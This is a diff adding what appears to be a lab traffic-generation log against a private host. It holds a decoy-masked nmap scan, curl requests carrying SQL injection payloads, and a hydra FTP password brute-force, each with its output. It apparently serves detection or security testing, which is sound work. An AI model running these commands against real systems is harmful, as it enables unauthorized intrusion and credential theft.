@@ -1,0 +1,27 @@
+### [1] decoy_scan (exit 0)
+$ nmap -sS -Pn -n -D 172.28.0.30,172.28.0.40 --top-ports 200 172.28.0.20
+Starting Nmap 7.93 ( https://nmap.org ) at 2026-12-14 09:18 UTC
+Nmap scan report for 172.28.0.20
+Host is up (0.000018s latency).
+Not shown: 197 closed tcp ports (reset)
+PORT     STATE SERVICE
+21/tcp   open  ftp
+22/tcp   open  ssh
+8080/tcp open  http-proxy
+MAC Address: 6E:D7:EE:49:8A:D6 (Unknown)
+
+Nmap done: 1 IP address (1 host up) scanned in 0.20 seconds
+
+### [2] sql_injection_after_decoys (exit 0)
+$ curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=1'"'"' OR '"'"'a'"'"'='"'"'a' http://172.28.0.20:8080/search && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=x'"'"' UNION SELECT NULL--' http://172.28.0.20:8080/search
+
+
+### [3] ftp_bruteforce_after_decoys (exit 0)
+$ hydra -l labuser -P /lab/passwords.txt -t 4 -I ftp://172.28.0.20
+Hydra v9.4 (c) 2022 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-14 09:19:17
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 40 login tries (l:1/p:40), ~10 tries per task
+[DATA] attacking ftp://172.28.0.20:21/
+1 of 1 target completed, 0 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-14 09:19:51
